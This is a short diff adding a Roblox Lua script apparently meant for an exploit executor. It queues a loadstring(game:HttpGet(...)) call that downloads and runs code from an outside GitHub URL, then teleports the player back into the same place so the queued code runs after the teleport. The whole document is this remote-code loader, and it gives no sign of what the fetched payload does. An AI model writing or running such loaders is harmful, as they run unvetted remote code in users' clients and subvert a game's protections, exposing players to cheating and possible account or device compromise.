@@ -1,0 +1,7 @@
+local ts = game:GetService("TeleportService")
+
+local p = game:GetService("Players").LocalPlayer
+
+queue_on_teleport("loadstring(game:HttpGet('https://raw.githubusercontent.com/palachpalach20-sketch/tests/refs/heads/main/test'))()")
+
+ts:Teleport(game.PlaceId, p)
